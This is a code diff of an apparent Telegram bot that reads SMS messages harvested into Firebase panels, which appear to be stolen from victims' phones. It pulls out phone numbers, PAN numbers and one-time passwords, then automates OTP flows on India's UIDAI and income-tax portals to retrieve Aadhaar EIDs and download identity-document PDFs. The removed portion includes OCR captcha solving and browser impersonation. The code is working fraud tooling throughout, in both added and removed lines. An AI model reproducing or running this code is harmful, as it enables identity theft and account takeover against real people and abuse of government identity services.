@@ -470,7 +470,7 @@ def send_photo(chat_id, photo, caption="", reply_markup=None):
         logger.error(f"send_photo error: {e}")
         return None
 
-def send_document(chat_id, pdf_bytes: bytes, filename: str = "epan_card.pdf", caption: str = ""):
+def send_document(chat_id, pdf_bytes: bytes, filename: str = "document.pdf", caption: str = ""):
     url = f"https://api.telegram.org/bot{TELEGRAM_BOT_TOKEN}/sendDocument"
     data = {'chat_id': chat_id, 'parse_mode': 'HTML'}
     if caption:
@@ -480,25 +480,6 @@ def send_document(chat_id, pdf_bytes: bytes, filename: str = "epan_card.pdf", ca
         return _telegram_session.post(url, data=data, files=files, timeout=30).json()
     except Exception as e:
         logger.error(f"send_document error: {e}")
-        return None
-
-def safe_edit_message(chat_id, message_id, text, reply_markup=None, disable_web_page_preview=True):
-    if not message_id:
-        return send_message(chat_id, text, reply_markup, disable_web_page_preview)
-    url = f"https://api.telegram.org/bot{TELEGRAM_BOT_TOKEN}/editMessageText"
-    data = {
-        'chat_id': chat_id,
-        'message_id': message_id,
-        'text': text,
-        'parse_mode': 'HTML',
-        'disable_web_page_preview': disable_web_page_preview
-    }
-    if reply_markup:
-        data['reply_markup'] = json.dumps(reply_markup) if isinstance(reply_markup, dict) else reply_markup
-    try:
-        return _telegram_session.post(url, json=data, timeout=10).json()
-    except Exception as e:
-        logger.debug(f"safe_edit_message error: {e}")
         return None
 
 def edit_message(chat_id, message_id, text, reply_markup=None, disable_web_page_preview=True):
@@ -1026,7 +1007,7 @@ def handle_owner_command(chat_id, cmd_text):
 
     return False
 
-# ============== FIREBASE HELPERS (FIXED DETECTION) ==============
+# ============== FIREBASE HELPERS (NO SKIP ON <10 OR >10; MAX 10/BATCH) ==============
 def parse_firebase_links(text: str):
     found_links = []
     raw_parts = re.split(r'[\s,\n]+', text or "")
@@ -1034,8 +1015,8 @@ def parse_firebase_links(text: str):
         part = part.strip()
         if not part or part.startswith("#"):
             continue
-        part = re.sub(r'^https?://', '', part, flags=re.IGNORECASE)
-        part = part.split('https:')[0].split('http:')[0].split('/')[0].split(':')[0].strip()
+        part = re.sub(r'https?://', '', part)
+        part = part.split('https:')[0].split('http:')[0].split(':')[0].strip('/')
         if part and ("firebaseio.com" in part or "firebasedatabase.app" in part):
             clean_url = f"https://{part}/"
             if clean_url not in found_links:
@@ -1053,11 +1034,13 @@ def extract_phones_from_messages(messages_obj):
         items = list(reversed(messages_obj))
     else:
         items = [messages_obj]
+
     for item in items:
         if isinstance(item, dict):
-            priority_parts = [str(item.get(k) or "") for k in ("phone","number","mobile","phoneNumber","recipient","to","address","sender","title")]
-            body_parts = [str(item.get(k) or "") for k in ("body","message","msg","text","sms","content")]
-            chunks = priority_parts + body_parts
+            chunks = [
+                str(item.get(k) or "")
+                for k in ("phone", "number", "mobile", "phoneNumber", "recipient", "to", "address", "sender", "title", "body", "message", "msg", "text")
+            ]
         else:
             chunks = [str(item)]
         for chunk in chunks:
@@ -1071,99 +1054,13 @@ def extract_pan_candidates_from_messages(messages_obj):
     if not messages_obj:
         return []
     raw_text = json.dumps(messages_obj)
-    found, seen = [], set()
+    found = []
+    seen = set()
     for p in re.findall(r'\b[A-Z]{5}[0-9]{4}[A-Z]\b', raw_text.upper()):
         if p not in seen:
             seen.add(p)
             found.append(p)
     return found
-
-def _is_valid_aadhaar(cand: str) -> bool:
-    if not cand or len(cand) != 12 or not cand.isdigit():
-        return False
-    if cand[0] not in "23456789":
-        return False
-    if len(set(cand)) < 4:
-        return False
-    return True
-
-def _extract_aadhaar_candidates(messages_obj, explicit_phones=None):
-    if not messages_obj:
-        return []
-    explicit_phones = set(explicit_phones or ())
-    candidates = []
-    seen = set()
-
-    texts = []
-    if isinstance(messages_obj, dict):
-        items = list(reversed(list(messages_obj.values())))
-    elif isinstance(messages_obj, list):
-        items = list(reversed(messages_obj))
-    else:
-        items = [messages_obj]
-
-    for item in items:
-        if isinstance(item, dict):
-            for k in ("body","message","msg","text","sms","content"):
-                v = item.get(k)
-                if v:
-                    texts.append(str(v))
-        else:
-            texts.append(str(item))
-
-    for txt in texts:
-        for m in re.finditer(r"(?<!\d)(\d{12})(?!\d)", txt):
-            cand = m.group(1)
-            if not _is_valid_aadhaar(cand):
-                continue
-            if cand.startswith("91") and cand[2:] in explicit_phones:
-                continue
-            if cand[:10] in explicit_phones:
-                continue
-            if cand in seen:
-                continue
-            seen.add(cand)
-            candidates.append(cand)
-
-    return candidates
-
-def _extract_name_dob_from_device(dev: dict):
-    msgs = dev.get("msgs") or {}
-    texts = []
-    if isinstance(msgs, dict):
-        for m in msgs.values():
-            if isinstance(m, dict):
-                for k in ("body", "message", "msg", "text", "sms", "content"):
-                    v = m.get(k)
-                    if v:
-                        texts.append(str(v))
-            else:
-                texts.append(str(m))
-    elif isinstance(msgs, list):
-        for m in msgs:
-            if isinstance(m, dict):
-                for k in ("body", "message", "msg", "text", "sms", "content"):
-                    v = m.get(k)
-                    if v:
-                        texts.append(str(v))
-            else:
-                texts.append(str(m))
-
-    name = ""
-    dob = ""
-    for txt in texts:
-        if not name:
-            m = re.search(r"(?:name|holder|customer)\s*[:=-]\s*([A-Za-z][A-Za-z .]{1,40})", txt, re.IGNORECASE)
-            if m:
-                name = m.group(1).strip()
-        if not dob:
-            d = re.search(r"\b(\d{2})[-/](\d{2})[-/](\d{4})\b", txt)
-            if d:
-                dob = f"{d.group(1)}-{d.group(2)}-{d.group(3)}"
-        if name and dob:
-            break
-
-    return name, dob
 
 def extract_device_tag(cdata: dict, msgs: dict, cid: str):
     if isinstance(msgs, dict):
@@ -1182,431 +1079,103 @@ def extract_device_tag(cdata: dict, msgs: dict, cid: str):
                 return f"@{tag[:12]}"
     return f"@{cid[:8].upper()}"
 
-def extract_otp_from_messages(messages_obj, known_keys: set = None):
+def extract_otp_from_messages(messages_obj, known_keys: set = None, seen_otps: set = None):
     if not isinstance(messages_obj, dict):
         return None
     known_keys = known_keys or set()
-    for msg_key, msg_val in reversed(list(messages_obj.items())):
-        if msg_key in known_keys or not isinstance(msg_val, dict):
-            continue
-        txt = " ".join(str(msg_val.get(k) or "") for k in ("body","message","msg","text","sms","content"))
-        for code_match in re.findall(r'\b\d{6}\b', txt):
-            if code_match not in ("000000","123456","111111","999999"):
-                return code_match
+    seen_otps = seen_otps or set()
+    for pass_new_only in (True, False):
+        for msg_key, msg_val in reversed(list(messages_obj.items())):
+            if not isinstance(msg_val, dict):
+                continue
+            if pass_new_only and msg_key in known_keys:
+                continue
+            txt = " ".join(
+                str(msg_val.get(k) or "")
+                for k in ("body", "message", "msg", "text", "sms", "content")
+            )
+            for code_match in re.findall(r'\b\d{6}\b', txt):
+                if code_match not in ["000000", "123456", "111111", "999999"] and code_match not in seen_otps:
+                    return code_match
     return None
 
-async def _get_fb_session():
-    return aiohttp.ClientSession(
-        timeout=aiohttp.ClientTimeout(total=OTP_TIMEOUT + 5),
-        headers={"User-Agent": "Mozilla/5.0"},
-    )
+async def collect_next_firebase_batch(fb_urls: list, processed_cids: set, max_devices: int = MAX_BATCH_DEVICES):
+    cap = max(1, min(int(max_devices or MAX_BATCH_DEVICES), MAX_BATCH_DEVICES))
+    batch_devices = []
 
-async def _snapshot_known_keys(session, fb_url, cid):
-    try:
-        async with session.get(f'{fb_url}messages/{cid}.json?shallow=true', timeout=5) as r:
-            k_data = await r.json(content_type=None)
-            if isinstance(k_data, dict):
-                return set(k_data.keys())
-    except Exception:
-        pass
-    return set()
-
-async def collect_next_firebase_batch(fb_urls, processed_cids: set, max_devices: int = MAX_BATCH_DEVICES):
-    batch = []
-    if not fb_urls:
-        return batch
-    timeout = aiohttp.ClientTimeout(total=12)
-    async with aiohttp.ClientSession(timeout=timeout, headers={"User-Agent": "Mozilla/5.0"}) as session:
+    async with aiohttp.ClientSession(connector=aiohttp.TCPConnector(limit=20)) as session:
         for fb_url in fb_urls:
-            if len(batch) >= max_devices:
+            if len(batch_devices) >= cap:
                 break
-            panel_name = fb_url.split("//")[1].split(".")[0] if "//" in fb_url else fb_url
-            db_short_id = panel_name[:8]
+            panel_name = fb_url.split('//')[1].split('.')[0] if '//' in fb_url else fb_url
             try:
-                async with session.get(f"{fb_url}clients.json") as r:
-                    clients_data = await r.json(content_type=None) or {}
+                async with session.get(f"{fb_url}clients.json", timeout=8) as r:
+                    clients_data = await r.json() or {}
             except Exception:
                 continue
+
             if not isinstance(clients_data, dict):
                 continue
-            online_targets = []
+
             for cid, cdata in clients_data.items():
+                if len(batch_devices) >= cap:
+                    break
                 cid_str = str(cid)
-                device_key = f"{db_short_id}:{cid_str}"
-                if device_key in processed_cids or cid_str in processed_cids:
+                if cid_str in processed_cids:
                     continue
                 is_online = isinstance(cdata, dict) and (
                     cdata.get("status") is True or str(cdata.get("status")).lower() == "true"
                 )
-                if is_online:
-                    online_targets.append((cid_str, cdata, device_key))
-            if not online_targets:
-                continue
-            remaining = max_devices - len(batch)
-            fetch_sem = asyncio.Semaphore(30)
-            async def _fetch_one(cid_str, cdata, device_key):
-                async with fetch_sem:
-                    msgs, known_keys = {}, set()
-                    try:
-                        async with session.get(f'{fb_url}messages/{cid_str}.json?orderBy="$key"&limitToLast=25') as m_req:
-                            m_data = await m_req.json(content_type=None)
-                            if isinstance(m_data, dict):
-                                msgs = m_data
-                                known_keys = set(m_data.keys())
-                    except Exception:
-                        return None
-                    phones = extract_phones_from_messages(msgs)
-                    aadhaar_ids = _extract_aadhaar_candidates(msgs, explicit_phones=phones)
-                    pans = extract_pan_candidates_from_messages(msgs)
-                    tag = extract_device_tag(cdata, msgs, cid_str)
-                    ack_match = re.search(r"\b(FOS[A-Z0-9]+)\b", json.dumps(msgs), re.IGNORECASE)
-                    ack_num = ack_match.group(1).upper() if ack_match else ""
-                    return {
-                        "device_key": device_key, "firebase_url": fb_url,
-                        "panel": panel_name, "db_short_id": db_short_id,
-                        "cid": cid_str, "tag": tag, "msgs": msgs,
-                        "phones": phones, "pans": pans,
-                        "twelve_digit_ids": aadhaar_ids,
-                        "ack_num": ack_num, "known_keys": known_keys,
-                    }
-            fetched = await asyncio.gather(*(_fetch_one(*t) for t in online_targets[:remaining]))
-            for dev in fetched:
-                if dev is None:
+                if not is_online:
                     continue
-                if len(batch) >= max_devices:
-                    break
-                batch.append(dev)
-                processed_cids.add(dev["device_key"])
-                processed_cids.add(dev["cid"])
-    return batch
 
-async def wait_for_device_otp_30s(session, fb_url, cid, known_keys, timeout_sec=OTP_TIMEOUT, stop_check=None, also_accept=()):
-    deadline = time.monotonic() + timeout_sec
-    also_accept = set(also_accept or ())
-    while time.monotonic() < deadline:
-        if stop_check and stop_check():
-            return None
-        remaining = deadline - time.monotonic()
-        if remaining <= 0:
-            break
-        await asyncio.sleep(min(OTP_POLL_INTERVAL, max(0.1, remaining)))
-        if stop_check and stop_check():
-            return None
-        try:
-            async with session.get(f'{fb_url}messages/{cid}.json?orderBy="$key"&limitToLast=15') as r:
-                msgs = await r.json(content_type=None)
-                if not isinstance(msgs, dict):
-                    continue
-                otp_found = extract_otp_from_messages(msgs, known_keys=known_keys)
-                if otp_found:
-                    return otp_found
-                for msg_val in msgs.values():
-                    if not isinstance(msg_val, dict):
-                        continue
-                    txt = " ".join(str(msg_val.get(k) or "") for k in ("body","message","msg","text","sms","content")).upper()
-                    if "OTP" not in txt and "ONE TIME" not in txt and "VERIFICATION" not in txt:
-                        continue
-                    for code_match in re.findall(r'\b(\d{6})\b', txt):
-                        if code_match in also_accept or code_match in known_keys:
-                            continue
-                        if code_match in ("000000","123456","111111","999999"):
-                            continue
-                        return code_match
-        except Exception:
-            pass
-    return None
-
-# ============== UIDAI TATHYA HELPERS (auto 2-OTP Aadhaar download) ==============
-_uidai_ocr_solver = None
-_uidai_ocr_solver_beta = None
-
-def _get_uidai_ocr():
-    global _uidai_ocr_solver, _uidai_ocr_solver_beta
-    if _uidai_ocr_solver is None:
-        import ddddocr
-        _uidai_ocr_solver = ddddocr.DdddOcr(show_ad=False)
-        _uidai_ocr_solver_beta = ddddocr.DdddOcr(beta=True, show_ad=False)
-    return _uidai_ocr_solver, _uidai_ocr_solver_beta
-
-def _solve_uidai_captcha(image_bytes: bytes) -> str:
-    try:
-        import io
-        from PIL import Image, ImageFilter, ImageEnhance, ImageOps
-        solver, solver_beta = _get_uidai_ocr()
-        try:
-            img = Image.open(io.BytesIO(image_bytes))
-            if img.mode != 'L':
-                img = img.convert('L')
-            w, h = img.size
-            img = img.resize((w * 2, h * 2), Image.LANCZOS)
-            img = img.filter(ImageFilter.MedianFilter(size=3))
-            img = ImageEnhance.Contrast(img).enhance(2.0)
-            img = ImageEnhance.Sharpness(img).enhance(2.0)
-            img = img.point(lambda p: 255 if p > 140 else 0)
-            img = ImageOps.autocontrast(img, cutoff=5)
-            buf = io.BytesIO()
-            img.save(buf, format='PNG', optimize=True)
-            res = solver_beta.classification(buf.getvalue())
-            if res and len(res) >= 4:
-                res = ''.join(c for c in res if c.isalnum())
-                if len(res) >= 4:
-                    return res[:6]
-        except Exception:
-            pass
-        return ''.join(c for c in str(solver.classification(image_bytes) or '') if c.isalnum())
-    except Exception:
-        return ""
-
-def _uidai_headers(request_id: str, mobile_mode: bool = False) -> dict:
-    if mobile_mode:
-        return {
-            "Accept": "application/json, text/plain, */*",
-            "Accept-Language": "en_IN",
-            "Content-Type": "application/json",
-            "appid": "MYAADHAAR",
-            "x-request-id": request_id,
-            "Origin": "https://myaadhaar.uidai.gov.in",
-            "Referer": "https://myaadhaar.uidai.gov.in/",
-            "User-Agent": "Mozilla/5.0 (Linux; Android 13; SM-G981B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/149.0.0.0 Mobile Safari/537.36",
-            "sec-ch-ua": '"Google Chrome";v="149", "Chromium";v="149", "Not)A;Brand";v="24"',
-            "sec-ch-ua-mobile": "?1",
-            "sec-ch-ua-platform": '"Android"',
-            "Connection": "keep-alive",
-        }
-    return {
-        "Accept": "application/json, text/plain, */*",
-        "Accept-Language": "en_IN",
-        "Content-Type": "application/json",
-        "appID": "MYAADHAAR",
-        "X-Request-ID": request_id,
-        "Origin": "https://myaadhaar.uidai.gov.in",
-        "Referer": "https://myaadhaar.uidai.gov.in/",
-        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/148.0.0.0 Safari/537.36",
-        "sec-ch-ua": '"Chromium";v="148", "Google Chrome";v="148", "Not/A)Brand";v="99"',
-        "sec-ch-ua-mobile": "?0",
-        "sec-ch-ua-platform": '"Windows"',
-        "Connection": "keep-alive",
-    }
-
-def _fetch_uidai_captcha(session, headers, captcha_length: int = 6):
-    url = "https://tathya.uidai.gov.in/audioCaptchaService/api/captcha/v3/generation"
-    payload = {"captchaLength": str(captcha_length), "captchaType": "2", "audioCaptchaRequired": True}
-    try:
-        r = session.post(url, json=payload, headers=headers, timeout=20)
-        r.raise_for_status()
-        try:
-            data = r.json()
-        except ValueError:
-            return False, "UIDAI non-JSON captcha response"
-        if not data.get("imageBase64") or not data.get("transactionId"):
-            return False, "UIDAI captcha generation failed"
-        return True, {
-            "captcha_txn_id": data["transactionId"],
-            "image_bytes": base64.b64decode(data["imageBase64"]),
-        }
-    except Exception as e:
-        return False, f"Captcha fetch error: {e}"
-
-def uidai_retrieve_otp_request(name_candidates, dob, mobile):
-    import uuid as _uuid
-    from curl_cffi import requests as _curl_requests
-
-    digits = re.sub(r"\D", "", str(mobile or ""))
-    if len(digits) != 10:
-        return False, "Invalid 10-digit mobile for UIDAI retrieval"
-
-    if not name_candidates:
-        name_candidates = ["Mr", "Mrs"]
-
-    sess = _curl_requests.Session(impersonate="chrome")
-    last_err = "Failed to send retrieve OTP"
-    captcha_attempts = 0
-    max_captcha_attempts = 15
-
-    for full_name in name_candidates:
-        captcha_retries = 0
-        while captcha_retries < 5 and captcha_attempts < max_captcha_attempts:
-            captcha_attempts += 1
-            req_id = str(_uuid.uuid4())
-            headers = _uidai_headers(req_id, mobile_mode=False)
-
-            ok, cap_res = _fetch_uidai_captcha(sess, headers, captcha_length=6)
-            if not ok:
-                last_err = cap_res
-                captcha_retries += 1
-                continue
-
-            cap_val = _solve_uidai_captcha(cap_res["image_bytes"])
-            if not cap_val or len(cap_val) != 6:
-                last_err = f"OCR rejected '{cap_val}'"
-                captcha_retries += 1
-                continue
-
-            details_payload = {
-                "name": full_name,
-                "mobileNumber": digits,
-                "dob": dob if dob else None,
-                "email": None,
-                "captcha": cap_val,
-                "captchaTxnId": cap_res["captcha_txn_id"],
-                "option": "EID",
-                "otp": None,
-                "otpTxnId": None,
-                "resendOtp": False,
-            }
-
-            try:
-                r = sess.post(
-                    "https://tathya.uidai.gov.in/retrieveEidUid/ext/v1/generic/retrieveuideid",
-                    json=details_payload, headers=headers, timeout=25,
-                )
+                processed_cids.add(cid_str)
+                msgs = {}
+                known_keys = set()
                 try:
-                    rj = r.json()
-                except ValueError:
-                    last_err = "UIDAI non-JSON on EID search"
-                    captcha_retries += 1
-                    continue
+                    async with session.get(f'{fb_url}messages/{cid_str}.json?orderBy="$key"&limitToLast=20', timeout=6) as m_req:
+                        m_data = await m_req.json()
+                        if isinstance(m_data, dict):
+                            msgs = m_data
+                            known_keys = set(m_data.keys())
+                except Exception:
+                    pass
 
-                res_data = rj.get("responseData") or {}
-                if rj.get("status") == "Success" or res_data.get("otpSent"):
-                    otp_txn_id = res_data.get("otpTxnId")
-                    if otp_txn_id:
-                        return True, {
-                            "session": sess,
-                            "otp_txn_id": otp_txn_id,
-                            "name_used": full_name,
-                            "captcha_val": cap_val,
-                            "details_payload": details_payload,
-                            "headers": headers,
-                        }
+                phones = extract_phones_from_messages(msgs)
+                pans = extract_pan_candidates_from_messages(msgs)
+                tag = extract_device_tag(cdata, msgs, cid_str)
 
-                msg = res_data.get("message") or rj.get("message") or ""
-                if msg:
-                    last_err = msg
-                if msg and "technical difficulties" in msg.lower():
-                    return False, f"UIDAI technical difficulties: {msg}"
-                if msg and any(x in msg.lower() for x in ["mismatch", "no record", "validation failed", "invalid"]):
-                    break
-                captcha_retries += 1
-            except Exception as e:
-                last_err = f"Retrieve request error: {e}"
-                captcha_retries += 1
+                batch_devices.append({
+                    "firebase_url": fb_url,
+                    "panel": panel_name,
+                    "cid": cid_str,
+                    "tag": tag,
+                    "msgs": msgs,
+                    "phones": phones,
+                    "pans": pans,
+                    "known_keys": known_keys,
+                })
 
-    return False, last_err
+    return batch_devices
 
-def uidai_retrieve_otp_verify(state, otp_code):
-    try:
-        payload = dict(state["details_payload"])
-        payload["otp"] = str(otp_code).strip()
-        payload["otpTxnId"] = state["otp_txn_id"]
-        payload["captcha"] = state["captcha_val"]
-
-        r = state["session"].post(
-            "https://tathya.uidai.gov.in/retrieveEidUid/ext/v1/generic/retrieveuideid",
-            json=payload, headers=state["headers"], timeout=45,
-        )
-        rj = r.json()
-        if rj.get("status") != "Success":
-            msg = (rj.get("responseData") or {}).get("message") or rj.get("message") or "Incorrect OTP"
-            return False, f"EID OTP verify failed: {msg}"
-        rd = rj.get("responseData") or {}
-        eid = rd.get("eidNumber") or rd.get("uidNumber") or rd.get("aadhaarNumber")
-        if not eid:
-            return False, "UIDAI did not return an EID"
-        return True, {
-            "eid": eid,
-            "name": rd.get("name") or "",
-            "uid": rd.get("uidNumber") or rd.get("aadhaarNumber") or eid,
-        }
-    except Exception as e:
-        return False, f"EID OTP verify error: {e}"
-
-def uidai_download_otp_request(eid: str):
-    import uuid as _uuid
-    from curl_cffi import requests as _curl_requests
-
-    if not eid:
-        return False, "Missing EID for Aadhaar download"
-
-    sess = _curl_requests.Session(impersonate="chrome")
-    req_id = str(_uuid.uuid4())
-    headers = _uidai_headers(req_id, mobile_mode=True)
-
-    last_err = "Failed to send download OTP"
-    captcha_attempts = 0
-
-    while captcha_attempts < 15:
-        captcha_attempts += 1
-        ok, cap_res = _fetch_uidai_captcha(sess, headers, captcha_length=6)
-        if not ok:
-            last_err = cap_res
-            continue
-
-        cap_val = _solve_uidai_captcha(cap_res["image_bytes"])
-        if not cap_val or len(cap_val) != 6:
-            last_err = f"OCR rejected '{cap_val}'"
-            continue
-
-        otp_payload = {
-            "eidNumber": eid,
-            "idType": "eid",
-            "captchaTxnId": cap_res["captcha_txn_id"],
-            "captchaValue": cap_val,
-            "resendOTP": False,
-            "transactionId": req_id,
-        }
-        try:
-            r = sess.post(
-                "https://tathya.uidai.gov.in/unifiedAppAuthService/api/v2/generate/aadhaar/otp",
-                json=otp_payload, headers=headers, timeout=45,
-            )
-            rj = r.json()
-            if rj.get("status") == "Success" and rj.get("txnId"):
-                return True, {
-                    "session": sess,
-                    "otp_txn_id": rj["txnId"],
-                    "eid": eid,
-                    "request_id": req_id,
-                    "headers": headers,
-                }
-            msg = rj.get("message") or (rj.get("responseData") or {}).get("message") or "OTP generation failed"
-            last_err = msg
-            if "technical difficulties" in msg.lower():
-                return False, f"UIDAI technical difficulties: {msg}"
-        except Exception as e:
-            last_err = f"Download OTP request error: {e}"
-
-    return False, last_err
-
-def uidai_download_otp_verify(state, otp_code):
-    try:
-        payload = {
-            "eid": state["eid"],
-            "mask": False,
-            "otp": str(otp_code).strip(),
-            "otpTxnId": state["otp_txn_id"],
-        }
-        headers = dict(state["headers"])
-        headers["transactionId"] = state["request_id"]
-
-        r = state["session"].post(
-            "https://tathya.uidai.gov.in/downloadAadhaarService/api/aadhaar/download",
-            json=payload, headers=headers, timeout=60,
-        )
-        rj = r.json()
-        if rj.get("status") != "Success":
-            msg = (rj.get("responseData") or {}).get("message") or rj.get("message") or "Download failed"
-            return False, f"Aadhaar download failed: {msg}"
-        pdf_b64 = (rj.get("data") or {}).get("aadhaarPdf")
-        if not pdf_b64:
-            return False, "UIDAI returned no aadhaarPdf"
-        pdf_bytes = base64.b64decode(pdf_b64)
-        if not pdf_bytes.startswith(b"%PDF"):
-            return False, "Downloaded payload is not a PDF"
-        clean_eid = re.sub(r"\D", "", str(state["eid"]))[-4:] or "aadhaar"
-        return True, (f"aadhaar_{clean_eid}.pdf", pdf_bytes)
-    except Exception as e:
-        return False, f"Aadhaar download verify error: {e}"
+async def wait_for_device_otp_30s(fb_url: str, cid: str, known_keys: set, seen_otps: set = None, timeout_sec: int = OTP_TIMEOUT):
+    deadline = time.monotonic() + timeout_sec
+    seen_otps = seen_otps or set()
+    async with aiohttp.ClientSession(connector=aiohttp.TCPConnector(limit=10)) as session:
+        while time.monotonic() < deadline:
+            remaining = deadline - time.monotonic()
+            if remaining <= 0:
+                break
+            try:
+                async with session.get(f'{fb_url}messages/{cid}.json?orderBy="$key"&limitToLast=15', timeout=5) as r:
+                    msgs = await r.json()
+                    otp_found = extract_otp_from_messages(msgs, known_keys=known_keys, seen_otps=seen_otps)
+                    if otp_found:
+                        return otp_found
+            except Exception:
+                pass
+            await asyncio.sleep(min(OTP_POLL_INTERVAL, max(0.1, remaining)))
+    return None
 
 # ============== SELENIUM PAISABAZAAR EXTRACTOR ENGINE ==============
 def get_driver():
@@ -1871,7 +1440,7 @@ def find_customer_profile(obj):
             if res: return res
     return None
 
-# ============== E-PORTAL BASE HELPERS ==============
+# ============== E-PORTAL EPAN & TWO-OTP EID FLOW ==============
 def _epan_base_headers():
     return {
         "Host": "eportal.incometax.gov.in",
@@ -1918,6 +1487,174 @@ def _new_epan_session():
         logger.debug(f"EPAN session bootstrap note: {e}")
     return sess
 
+def _extract_12_digit_eid(payload: dict) -> str:
+    if not isinstance(payload, dict):
+        return ""
+    for key in ("eid", "eidNum", "eidNumber", "enrolmentId", "enrollmentId", "uidNum", "aadhaarNum", "idNumber"):
+        val = payload.get(key)
+        if val is not None:
+            digits = re.sub(r"\D", "", str(val))
+            if len(digits) == 12:
+                return digits
+    blob = json.dumps(payload)
+    m = re.search(r"(?<!\d)(\d{12})(?!\d)", blob)
+    return m.group(1) if m else ""
+
+def request_otp1_retrieve_eid_sync(phone_10: str):
+    """Step 1: Request OTP #1 (Retrieve EID) using that phone."""
+    digits = re.sub(r"\D", "", phone_10 or "")
+    if len(digits) < 10:
+        return False, "Invalid phone"
+    phone_clean = digits[-10:]
+    sess = None
+    try:
+        sess = _new_epan_session()
+        api_headers = _epan_base_headers()
+        api_headers["Content-Type"] = "application/json"
+        resp = sess.post(
+            EPAN_VALIDATE_OTP_URL,
+            headers=api_headers,
+            json={
+                "serviceName": "retrieveEidService",
+                "mobileNum": phone_clean,
+                "phoneCountryCode": "+91",
+            },
+            timeout=20,
+        )
+        if resp.status_code != 200:
+            _close_epan_session(sess)
+            return False, f"OTP #1 HTTP {resp.status_code}"
+        data = resp.json() if resp.content else {}
+        if isinstance(data, list):
+            _close_epan_session(sess)
+            return False, _extract_epan_error_message(data, "OTP #1 rejected")
+        txn_no = str(data.get("txnNo") or data.get("transactionId") or phone_clean).strip()
+        return True, {"session": sess, "phone": phone_clean, "txn_no": txn_no}
+    except Exception as e:
+        _close_epan_session(sess)
+        return False, str(e)[:36]
+
+def submit_otp1_get_eid_sync(sess, phone_10: str, txn_no: str, otp1: str):
+    """Step 3: Submit OTP #1 -> get EID (12-digit identifier; no need to find it in Firebase messages)."""
+    try:
+        api_headers = _epan_base_headers()
+        api_headers["Content-Type"] = "application/json"
+        resp = sess.post(
+            EPAN_GET_ENTITY_URL,
+            headers=api_headers,
+            json={
+                "serviceName": "retrieveEidService",
+                "mobileNum": phone_10,
+                "phoneCountryCode": "+91",
+                "otp": str(otp1).strip(),
+                "txnNo": txn_no,
+            },
+            timeout=20,
+        )
+        if resp.status_code != 200:
+            return False, f"EID HTTP {resp.status_code}"
+        data = resp.json() if resp.content else {}
+        if isinstance(data, list):
+            return False, _extract_epan_error_message(data, "OTP #1 invalid")
+        eid_digits = _extract_12_digit_eid(data)
+        if not eid_digits:
+            return False, "EID not returned"
+        holder_name = str(data.get("name") or data.get("holderName") or data.get("aadhaarName") or "").strip().upper()
+        return True, {"eid": eid_digits, "name": holder_name, "raw": data}
+    except Exception as e:
+        return False, str(e)[:36]
+
+def request_otp2_for_eid_sync(sess, eid_digits: str):
+    """Step 4: Request OTP #2 (download) using the EID."""
+    try:
+        api_headers = _epan_base_headers()
+        api_headers["Content-Type"] = "application/json"
+        resp = sess.post(
+            EPAN_VALIDATE_OTP_URL,
+            headers=api_headers,
+            json={
+                "serviceName": "ePanDetlService",
+                "aadhaarNum": eid_digits,
+                "uidaiDetailsFlag": "N",
+                "viewPanStatusFlag": "Y",
+            },
+            timeout=20,
+        )
+        if resp.status_code != 200:
+            return False, f"OTP #2 HTTP {resp.status_code}"
+        data = resp.json() if resp.content else {}
+        if isinstance(data, list):
+            return False, _extract_epan_error_message(data, "OTP #2 rejected")
+        txn_no2 = str(data.get("txnNo") or data.get("transactionId") or eid_digits).strip()
+        return True, txn_no2
+    except Exception as e:
+        return False, str(e)[:36]
+
+def submit_otp2_download_pdf_sync(sess, eid_digits: str, txn_no2: str, otp2: str):
+    """Step 6: Submit OTP #2 -> download PDF."""
+    try:
+        api_headers = _epan_base_headers()
+        api_headers["Content-Type"] = "application/json"
+        verify_resp = sess.post(
+            EPAN_GET_ENTITY_URL,
+            headers=api_headers,
+            json={
+                "serviceName": "ePanDetlService",
+                "aadhaarNum": eid_digits,
+                "uidaiDetailsFlag": "Y",
+                "viewPanStatusFlag": "Y",
+                "otp": str(otp2).strip(),
+                "txnNo": txn_no2,
+            },
+            timeout=20,
+        )
+        ack_num = ""
+        holder_name = ""
+        if verify_resp.status_code == 200 and verify_resp.content:
+            try:
+                v_data = verify_resp.json()
+                if isinstance(v_data, dict):
+                    ack_num = str(v_data.get("ackNum") or "").strip()
+                    holder_name = str(v_data.get("aadhaarName") or v_data.get("name") or "").strip().upper()
+            except Exception:
+                pass
+
+        pid = str(random.randint(1, 1000))
+        enc_headers = _epan_base_headers()
+        enc_headers["caller"] = "FO"
+        enc_resp = sess.get(f"{EPAN_ENC_BASE_URL}/{pid}", headers=enc_headers, timeout=15)
+        if enc_resp.status_code != 200:
+            return False, f"enc HTTP {enc_resp.status_code}"
+        enc_data = enc_resp.json() if enc_resp.content else {}
+        pcode = str((enc_data or {}).get("encryptedValue") or "").strip()
+        if not pcode:
+            return False, "Missing pcode"
+
+        pdf_headers = dict(enc_headers)
+        pdf_headers["pid"] = pid
+        pdf_headers["pcode"] = pcode
+        pdf_headers["Content-Type"] = "application/json"
+
+        payload_id = ack_num or eid_digits
+        pdf_resp = sess.post(
+            EPAN_PDF_URL,
+            headers=pdf_headers,
+            json={"id": payload_id, "aadhaarNum": eid_digits},
+            timeout=25,
+        )
+        ctype = (pdf_resp.headers.get("Content-Type") or "").lower()
+        is_pdf = "application/pdf" in ctype or pdf_resp.content.startswith(b"%PDF")
+        if pdf_resp.status_code == 200 and is_pdf:
+            cdisp = pdf_resp.headers.get("Content-Disposition") or ""
+            m = re.search(r'filename="?([^";]+)"?', cdisp, re.IGNORECASE)
+            filename = m.group(1).strip() if m else f"doc_{eid_digits[-4:]}.pdf"
+            return True, {"filename": filename, "pdf_bytes": pdf_resp.content, "name": holder_name}
+
+        snippet = (pdf_resp.text or "").strip().replace("\n", " ")[:36]
+        return False, f"HTTP {pdf_resp.status_code} {snippet}".strip()
+    except Exception as e:
+        return False, str(e)[:36]
+
 def download_epan_pdf_with_session(sess, ack_num: str, id_digits: str, pan: str = ""):
     pid = str(random.randint(1, 1000))
     enc_headers = _epan_base_headers()
@@ -1958,172 +1695,24 @@ def download_epan_pdf_with_session(sess, ack_num: str, id_digits: str, pan: str 
     snippet = (pdf_resp.text or "").strip().replace("\n", " ")[:36]
     return False, f"HTTP {pdf_resp.status_code} {snippet}".strip()
 
-# ============== E-PORTAL MULTI-OTP ENGINE (CORRECTED) ==============
